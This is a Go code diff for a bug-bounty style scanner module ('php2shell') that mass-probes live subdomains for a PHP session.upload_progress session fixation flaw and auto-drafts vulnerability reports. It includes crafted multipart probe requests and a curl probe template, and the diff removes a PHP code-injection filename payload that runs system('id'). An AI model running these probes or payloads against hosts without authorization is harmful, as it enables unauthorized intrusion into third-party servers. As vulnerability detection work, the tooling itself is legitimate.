@@ -2,15 +2,18 @@ package api
 
 import (
 	"crypto/tls"
+	"encoding/json"
 	"fmt"
 	"net/http"
+	"net/url"
+	"os"
+	"path/filepath"
 	"regexp"
 	"strings"
 	"sync"
 	"sync/atomic"
 	"time"
 
-	"github.com/gin-gonic/gin"
 	"github.com/h0tak88r/AutoAR/internal/db"
 	"github.com/h0tak88r/AutoAR/internal/utils"
 )
@@ -92,6 +95,11 @@ func atoiSafe(s string) int {
 func php2shellClient() *http.Client {
 	return &http.Client{
 		Timeout: 8 * time.Second,
+		// No redirect-following: a followed 301/302 silently converts the
+		// multipart POST into a bodyless GET, so the probe never reaches PHP
+		// (the probeV2 fallback walks the Location target and /index.php
+		// explicitly instead).
+		CheckRedirect: func(req *http.Request, via []*http.Request) error { return http.ErrUseLastResponse },
 		Transport: &http.Transport{
 			TLSClientConfig:   &tls.Config{InsecureSkipVerify: true},
 			DisableKeepAlives: true,
@@ -132,10 +140,12 @@ func php2shellGet(client *http.Client, url string) (*php2shellResp, error) {
 	return php2shellDo(client, "GET", url, "", "")
 }
 
-// php2shellBehavioral sends the invalid-session-ID multipart (Ademking/ikow
+// php2shellBehavioralAt sends the invalid-session-ID multipart (Ademking/ikow
 // template) and returns the matched warning, trying POST first and a
 // GET-with-body fallback (PHP 8.4 request_parse_body / POST-only-WAF bypass).
-func php2shellBehavioral(client *http.Client, baseURL string) (string, map[string]any) {
+// On a hit it immediately replays a legal-charset differential control; a
+// control that warns too means generic verbosity, and the hit is discarded.
+func php2shellBehavioralAt(client *http.Client, url string) (string, map[string]any) {
 	const marker = "p2scheck"
 	const sid = "nuclei/INVALID_p2s_behavioral_probe"
 	const boundary = "----Nucleip2scheck"
@@ -150,7 +160,7 @@ func php2shellBehavioral(client *http.Client, baseURL string) (string, map[strin
 	ctype := "multipart/form-data; boundary=" + boundary
 	out := map[string]any{}
 	for _, method := range []string{"POST", "GET"} {
-		resp, err := php2shellDo(client, method, baseURL+"/", body, ctype)
+		resp, err := php2shellDo(client, method, url, body, ctype)
 		if err != nil {
 			out[strings.ToLower(method)] = "ERR"
 			continue
@@ -158,6 +168,18 @@ func php2shellBehavioral(client *http.Client, baseURL string) (string, map[strin
 		out[strings.ToLower(method)] = resp.Status
 		if m := php2shellWarnRe.FindString(resp.Body); m != "" {
 			out["via"] = method
+			// Differential control: same request, legal-charset SID. The
+			// warning proves the fixation primitive only when the control
+			// stays silent; a warning on both is error verbosity.
+			ctlStatus, ctlWarned := php2shellControl(client, method, url)
+			out["ctl_status"] = ctlStatus
+			if ctlWarned {
+				out["ctl"] = "also-warns(verbosity-FP)"
+				return "", out
+			}
+			if ctlStatus != "" {
+				out["ctl"] = "clean(differential)"
+			}
 			return m, out
 		}
 		// POST explicitly refused → the GET variant is the meaningful datapoint
@@ -168,38 +190,27 @@ func php2shellBehavioral(client *http.Client, baseURL string) (string, map[strin
 	return "", out
 }
 
-// php2shellPrimitive sends the ikow session-injection probes (benign
-// filenames; the PHP code rides inside a filename string, never executed).
-func php2shellPrimitive(client *http.Client, baseURL string) map[string]any {
-	out := map[string]any{}
-	for key, fn := range map[string]string{
-		"p1": "normal.txt",
-		"p2": "<?php system('id');echo 'RCE';?>",
-	} {
-		sid := "p2splatformprobe0000000000" + key
-		boundary := "P2SCHECK"
-		body := "--" + boundary + "\r\n" +
-			"Content-Disposition: form-data; name=\"PHPSESSID\"\r\n\r\n" + sid + "\r\n" +
-			"--" + boundary + "\r\n" +
-			"Content-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\nx\r\n" +
-			"--" + boundary + "\r\n" +
-			"Content-Disposition: form-data; name=\"f\"; filename=\"" + fn + "\"\r\n\r\nZ\r\n" +
-			"--" + boundary + "--\r\n"
-		resp, err := php2shellDo(client, "POST", baseURL+"/", body, "multipart/form-data; boundary="+boundary)
-		if err != nil {
-			out[key] = "ERR"
-			continue
-		}
-		out[key] = resp.Status
-		if x := resp.Header.Get("X-Powered-By"); x != "" {
-			out[key+"_xpb"] = x
-		}
+// php2shellControl replays the behavioral request shape with a legal-charset
+// session ID on the method that produced the warning.
+func php2shellControl(client *http.Client, method, url string) (string, bool) {
+	const boundary = "----Nucleip2scheck"
+	body := "--" + boundary + "\r\n" +
+		"Content-Disposition: form-data; name=\"PHPSESSID\"\r\n\r\np2sdifferentialcontrol000000\r\n" +
+		"--" + boundary + "\r\n" +
+		"Content-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\np2scheck\r\n" +
+		"--" + boundary + "\r\n" +
+		"Content-Disposition: form-data; name=\"f\"; filename=\"p2scheck.txt\"\r\n" +
+		"Content-Type: text/plain\r\n\r\nZ\r\n" +
+		"--" + boundary + "--\r\n"
+	resp, err := php2shellDo(client, method, url, body, "multipart/form-data; boundary="+boundary)
+	if err != nil {
+		return "", false // control indeterminate: keep the hit, no differential claim
 	}
-	return out
+	return fmt.Sprintf("%s:%d", method, resp.Status), php2shellWarnRe.MatchString(resp.Body)
 }
 
 // php2shellReportMD writes a ready-to-file report for a validated host.
-func php2shellReportMD(host, verdict, version, behavioral string) string {
+func php2shellReportMD(host, verdict, version, behavioral string, primitive map[string]any) string {
 	var b strings.Builder
 	fmt.Fprintf(&b, "# %s — session.upload_progress session fixation (PHP2Shell) on %s\n\n", host, host)
 	b.WriteString("**Vulnerability:** rfc1867 `session.upload_progress` session fixation (CWE-384) — the PHP2Shell family. A `PHPSESSID` supplied in a multipart/form-data body is honored by the upload-progress handler even with `session.use_only_cookies=On`, letting an unauthenticated attacker choose the session identifier and inject an unsanitized filename into the session file. Fix: php-src PR #22113 (not yet released). Related RCE arms: GHSA-w8hw-w9fx-j79w and GHSA-6wmf-4rv5-p3rp (CVE-2026-109618/109619, patched in 8.2.35/8.3.36/8.4.27/8.5.12).\n\n")
@@ -208,6 +219,9 @@ func php2shellReportMD(host, verdict, version, behavioral string) string {
 	b.WriteString("  --data-binary $'------Np2s\\r\\nContent-Disposition: form-data; name=\"PHPSESSID\"\\r\\n\\r\\nnuclei/INVALID\\r\\n------Np2s\\r\\nContent-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\\r\\n\\r\\nx\\r\\n------Np2s\\r\\nContent-Disposition: form-data; name=\"f\"; filename=\"a.txt\"\\r\\n\\r\\nZ\\r\\n------Np2s--\\r\\n'\n```\n\n")
 	if behavioral != "" {
 		fmt.Fprintf(&b, "**Observed response warning (behavioral proof):** `%s` — emitted by the host's request startup when it accepts the attacker-chosen session identifier. This warning only appears when the vulnerable handler processes the injected session ID; it is the demonstration.\n\n", behavioral)
+		if primitive != nil && primitive["ctl"] == "clean(differential)" {
+			fmt.Fprintf(&b, "**Differential control:** the same request replayed with a legal-charset session ID (`p2sdifferentialcontrol000000`) produced no warning on the same endpoint (control response: `%v`). The warning appears only for the injected illegal-charset identifier — the session subsystem processed the attacker-supplied session ID, this is not a generic error page.\n\n", primitive["ctl_status"])
+		}
 	}
 	if version != "" {
 		fmt.Fprintf(&b, "**PHP version:** %s (via response header). ", version)
@@ -236,6 +250,13 @@ func php2shellWriteFinding(scanID, host, verdict, version, versionSource, behavi
 	}
 	if behavioral != "" {
 		notes += fmt.Sprintf(" BEHAVIORAL: host emitted `%s` — fixation primitive demonstrated (display_errors on).", behavioral)
+		if primitive != nil {
+			if ctl, _ := primitive["ctl"].(string); ctl == "clean(differential)" {
+				notes += " DIFFERENTIAL CONTROL clean (legal-charset SID silent)."
+			} else if ctl, _ := primitive["ctl"].(string); strings.Contains(ctl, "also-warns") {
+				notes += " CONTROL WARNED TOO — verbosity FP, behavioral suppressed."
+			}
+		}
 	} else {
 		notes += " No behavioral warning (display_errors off or hardened) — version-arm evidence only."
 	}
@@ -248,7 +269,7 @@ func php2shellWriteFinding(scanID, host, verdict, version, versionSource, behavi
 		ScanID: scanID, Module: "php2shell",
 		TemplateID: "GHSA-w8hw-w9fx-j79w+GHSA-6wmf-4rv5-p3rp+PR22113",
 		MatchedAt:  host,
-		ReportMD:   php2shellReportMD(host, verdict, version, behavioral),
+		ReportMD:   php2shellReportMD(host, verdict, version, behavioral, primitive),
 	})
 }
 
@@ -261,77 +282,41 @@ func php2shellVerLabel(version string) string {
 
 const php2shellWorkers = 60
 
-// apiRunPhp2Shell is the dashboard route (POST /api/scan/php2shell/run).
-func apiRunPhp2Shell(c *gin.Context) {
-	_ = db.Init()
-	var req struct {
-		Root string `json:"root"`
-		Name string `json:"name"`
-	}
-	_ = c.ShouldBindJSON(&req)
-	scanID, _, err := launchPhp2ShellSweep(req.Root, req.Name, currentUsername(c), false, 0)
-	if err != nil {
-		c.JSON(http.StatusBadRequest, gin.H{"error": err.Error()})
-		return
-	}
-	c.JSON(http.StatusOK, gin.H{"status": "started", "scan_id": scanID,
-		"message": "php2shell scan started"})
-}
+// php2shellBatch is how many hosts are processed between checkpoints.
+const php2shellBatch = 10000
 
-// launchPhp2ShellSweep is the dashboard/MCP-shared php2shell scan (blank root
-// = whole live corpus, mirroring the port-surface sweep). phpOnly restricts
-// to hosts already fingerprinted as PHP (much faster); workers overrides the
-// pool size (0 = default 60).
-func launchPhp2ShellSweep(rawRoot, name, actor string, phpOnly bool, workers int) (string, string, error) {
-	target := "global-subdomains"
-	if r := strings.TrimSpace(rawRoot); r != "" {
-		target = r
-	}
+type php2shellHostURL struct{ host, url string }
+
+// runPhp2ShellSweep probes hosts in id-ordered pages, checkpointing after each
+// so a restart (a deploy) continues instead of starting over. Global sweeps
+// stream from the DB (bounded memory); a single root uses its stored host
+// list. A re-probed host's finding is deduped by its php2shell:<host> fkey, so
+// resuming a partly-done page is harmless. Returns the number of vulnerable
+// hosts. When aggregated is true it runs as a check inside a larger scan
+// (zerodays): it skips its own scan-stat updates and completion webhook (the
+// orchestrator totals them) but still creates findings and keeps its checkpoint.
+func runPhp2ShellSweep(scanID, target string, phpOnly bool, workers int, aggregated bool) (int, error) {
 	if workers <= 0 || workers > 200 {
 		workers = php2shellWorkers
 	}
-	scanID := "php2shell-" + time.Now().Format("20060102150405") + "-" + generateScanID(nil)[:8]
-	recordScanInitiator(scanID, actor)
-	recordScanName(scanID, name)
-	command := fmt.Sprintf("inprocess:php2shell target=%s", target)
-	utils.SendPurposeWebhookErr("scans", "🛰️ **php2shell v2 scan** — `"+nonEmptyStr(name, target)+"` launched (version+presence+behavioral+GET-variant, patch-aware verdicts, auto-report drafts).")
+	client := php2shellClient()
+	global := target == "global-subdomains"
 
-	go RunScanInProcessWithCommand(scanID, "php2shell", target, command, func() error {
-		stdLog(scanID, "[INFO] Streaming live hosts for %s…", target)
-		type hostURL struct{ host, url string }
-		var hosts []hostURL
-		if target == "global-subdomains" {
-			var cursor int64
-			for {
-				subs, next, err := db.ListLiveSubdomainsAfter(cursor, 5000)
-				if err != nil || len(subs) == 0 {
-					break
-				}
-				for _, sub := range subs {
-					u := sub.BestURL()
-					if u != "" {
-						hosts = append(hosts, hostURL{hostOfURL(u), u})
-					}
-				}
-				cursor = next
-			}
-		} else {
-			if urls, err := db.ListLiveSubdomainURLs(target); err == nil {
-				for _, u := range urls {
-					hosts = append(hosts, hostURL{hostOfURL(u), u})
-				}
-			}
-		}
+	var ck php2shellCheckpoint
+	var resumed bool
+	if global {
+		ck, resumed = loadPhp2shellCheckpoint(scanID)
+		defer clearPhp2shellCheckpoint(scanID)
+	}
+	var processed, vuln int64 = ck.Processed, ck.Vuln
+	var mu sync.Mutex
+
+	// processBatch runs one page of hosts through the worker pool and returns.
+	processBatch := func(hosts []php2shellHostURL) {
 		if len(hosts) == 0 {
-			stdLog(scanID, "[WARN] no live hosts found for %s", target)
-			return fmt.Errorf("no live hosts")
+			return
 		}
-		stdLog(scanID, "[INFO] %d live host(s) — php2shell v2 union scan (%d workers)…", len(hosts), workers)
-
-		client := php2shellClient()
-		jobs := make(chan hostURL, workers*4)
-		var processed, vuln int64
-		var mu sync.Mutex
+		jobs := make(chan php2shellHostURL, workers*4)
 		var wg sync.WaitGroup
 		for w := 0; w < workers; w++ {
 			wg.Add(1)
@@ -347,8 +332,10 @@ func launchPhp2ShellSweep(rawRoot, name, actor string, phpOnly bool, workers int
 						mu.Unlock()
 					}
 					if n%20000 == 0 {
-						stdLog(scanID, "[INFO] %d/%d hosts — %d vulnerable so far", n, len(hosts), atomic.LoadInt64(&vuln))
-						_ = db.UpdateScanStats(scanID, int(n), 0)
+						stdLog(scanID, "[INFO] %d hosts probed — %d vulnerable so far", n, atomic.LoadInt64(&vuln))
+						if !aggregated {
+							_ = db.UpdateScanStats(scanID, int(n), 0)
+						}
 					}
 				}
 			}()
@@ -358,15 +345,121 @@ func launchPhp2ShellSweep(rawRoot, name, actor string, phpOnly bool, workers int
 		}
 		close(jobs)
 		wg.Wait()
+	}
 
-		stdLog(scanID, "[OK] php2shell v2 complete: %d hosts — %d vulnerable (findings + report drafts created)", len(hosts), vuln)
+	if global {
+		if resumed {
+			stdLog(scanID, "[INFO] Resuming php2shell after a restart: %d host(s) already probed%s", ck.Processed, phpTagFor(phpOnly))
+		} else {
+			stdLog(scanID, "[INFO] php2shell v2 sweep over every live host%s (%d workers)…", phpTagFor(phpOnly), workers)
+		}
+		cursor := ck.LastID
+		for {
+			if ctx := scanContext(scanID); ctx != nil && ctx.Err() != nil {
+				return int(atomic.LoadInt64(&vuln)), fmt.Errorf("php2shell cancelled after %d host(s): %w", atomic.LoadInt64(&processed), ctx.Err())
+			}
+			var (
+				subs []db.GlobalSubdomain
+				next int64
+				err  error
+			)
+			if phpOnly {
+				subs, next, err = db.ListLivePHPSubdomainsAfter(cursor, php2shellBatch)
+			} else {
+				subs, next, err = db.ListLiveSubdomainsAfter(cursor, php2shellBatch)
+			}
+			if err != nil {
+				return int(atomic.LoadInt64(&vuln)), fmt.Errorf("php2shell host dump failed after %d host(s): %w", atomic.LoadInt64(&processed), err)
+			}
+			if len(subs) == 0 {
+				break
+			}
+			hosts := make([]php2shellHostURL, 0, len(subs))
+			for _, sub := range subs {
+				if u := sub.BestURL(); u != "" {
+					hosts = append(hosts, php2shellHostURL{hostOfURL(u), u})
+				}
+			}
+			processBatch(hosts)
+			cursor = next
+			savePhp2shellCheckpoint(scanID, php2shellCheckpoint{LastID: cursor, Processed: atomic.LoadInt64(&processed), Vuln: atomic.LoadInt64(&vuln)})
+		}
+	} else {
+		subs, err := db.ListSubdomainsWithStatus(target)
+		if err != nil {
+			return 0, fmt.Errorf("php2shell host list for %s: %w", target, err)
+		}
+		hosts := make([]php2shellHostURL, 0, len(subs))
+		for _, sub := range subs {
+			if !sub.IsLive || (phpOnly && !strings.Contains(strings.ToLower(sub.Techs), "php")) {
+				continue
+			}
+			if u := sub.BestURL(); u != "" {
+				hosts = append(hosts, php2shellHostURL{hostOfURL(u), u})
+			}
+		}
+		if len(hosts) == 0 {
+			reason := "no live hosts"
+			if phpOnly {
+				reason = "no PHP-fingerprinted live hosts (clear PHP-only to scan all)"
+			}
+			stdLog(scanID, "[WARN] %s for %s", reason, target)
+			return 0, fmt.Errorf("%s", reason)
+		}
+		stdLog(scanID, "[INFO] %d live host(s) — php2shell v2 scan of %s%s (%d workers)…", len(hosts), target, phpTagFor(phpOnly), workers)
+		processBatch(hosts)
+	}
+
+	total := atomic.LoadInt64(&processed)
+	v := atomic.LoadInt64(&vuln)
+	stdLog(scanID, "[OK] php2shell v2 complete: %d hosts — %d vulnerable (findings + report drafts created)", total, v)
+	if !aggregated {
 		utils.SendMonitorWebhook(fmt.Sprintf(
-			"🛰️ **php2shell v2 scan complete** — `%s`\nHosts: %d · vulnerable: %d (report drafts auto-created in findings)",
-			target, len(hosts), vuln))
-		return nil
-	})
-	return scanID, "php2shell v2 scan launched for " + target, nil
+			"[SCAN] **php2shell v2 scan complete** — `%s`\nHosts: %d · vulnerable: %d (report drafts auto-created in findings)",
+			target, total, v))
+	}
+	return int(v), nil
 }
+
+func phpTagFor(phpOnly bool) string {
+	if phpOnly {
+		return " · PHP-fingerprinted only"
+	}
+	return ""
+}
+
+// php2shellCheckpoint records a global sweep's progress between host pages so a
+// restart resumes from the last page instead of re-probing the whole corpus.
+type php2shellCheckpoint struct {
+	LastID    int64 `json:"last_id"`
+	Processed int64 `json:"processed"`
+	Vuln      int64 `json:"vuln"`
+}
+
+func php2shellCheckpointPath(scanID string) string {
+	return filepath.Join(utils.GetScanResultsDir(scanID), ".php2shell-checkpoint.json")
+}
+
+func loadPhp2shellCheckpoint(scanID string) (php2shellCheckpoint, bool) {
+	var ck php2shellCheckpoint
+	raw, err := os.ReadFile(php2shellCheckpointPath(scanID))
+	if err != nil || json.Unmarshal(raw, &ck) != nil || ck.LastID <= 0 {
+		return php2shellCheckpoint{}, false
+	}
+	return ck, true
+}
+
+func savePhp2shellCheckpoint(scanID string, ck php2shellCheckpoint) {
+	p := php2shellCheckpointPath(scanID)
+	raw, _ := json.Marshal(ck)
+	if err := os.MkdirAll(filepath.Dir(p), 0o755); err == nil {
+		if os.WriteFile(p+".tmp", raw, 0o644) == nil {
+			_ = os.Rename(p+".tmp", p)
+		}
+	}
+}
+
+func clearPhp2shellCheckpoint(scanID string) { _ = os.Remove(php2shellCheckpointPath(scanID)) }
 
 // php2shellProbeV2 is the full union probe: fingerprint → presence → phpinfo
 // → behavioral (POST + GET variant) → patch-aware verdict.
@@ -388,7 +481,7 @@ func php2shellProbeV2(client *http.Client, host, baseURL string) php2shellResult
 		}
 	}
 	presence := []string{}
-	if c := resp.Header.Get("Set-Cookie"); strings.Contains(strings.ToLower(c), "phpsessd") {
+	if c := resp.Header.Get("Set-Cookie"); strings.Contains(strings.ToLower(c), "phpsessid") {
 		presence = append(presence, "PHPSESSID")
 	}
 	if loc := resp.Header.Get("Location"); strings.HasSuffix(strings.ToLower(loc), ".php") || strings.Contains(strings.ToLower(loc), ".php?") {
@@ -411,11 +504,48 @@ func php2shellProbeV2(client *http.Client, host, baseURL string) php2shellResult
 	}
 
 	// Behavioral probe runs whenever the host looks PHP (version or presence).
+	// A redirect on "/" means the multipart POST never executed PHP (the
+	// no-follow client surfaces the 3xx): the Location target, then
+	// /index.php (assetnote concept), are tried before giving up.
 	phpish := ver != "" || len(presence) > 0
+	behavioralURL := baseURL + "/"
+	if resp.Status >= 300 && resp.Status < 400 {
+		var candidates []string
+		if loc := resp.Header.Get("Location"); loc != "" {
+			if u, perr := url.Parse(baseURL); perr == nil {
+				if lu, lerr := u.Parse(loc); lerr == nil && (lu.Scheme == "http" || lu.Scheme == "https") && lu.Host == u.Host {
+					candidates = append(candidates, lu.String())
+				}
+			}
+		}
+		candidates = append(candidates, baseURL+"/index.php")
+		for _, cand := range candidates {
+			r2, err2 := php2shellGet(client, cand)
+			if err2 != nil {
+				continue
+			}
+			for _, h := range []string{"X-Powered-By", "Server", "X-PHP-Version"} {
+				if v := r2.Header.Get(h); v != "" {
+					if m := php2shellVerRe.FindStringSubmatch(v); m != nil && ver == "" {
+						ver, src = m[1]+"."+m[2]+"."+m[3], strings.ToLower(h)
+					}
+					break
+				}
+			}
+			if strings.Contains(r2.Body, ".php") {
+				presence = append(presence, "body-php-refs(fallback)")
+			}
+			if ver != "" || len(presence) > 0 || strings.HasSuffix(cand, ".php") {
+				phpish = true
+				behavioralURL = cand
+				break
+			}
+		}
+	}
 	behavioral := ""
 	var behavioralMeta map[string]any
 	if phpish {
-		behavioral, behavioralMeta = php2shellBehavioral(client, baseURL)
+		behavioral, behavioralMeta = php2shellBehavioralAt(client, behavioralURL)
 	}
 
 	versionClass := ""
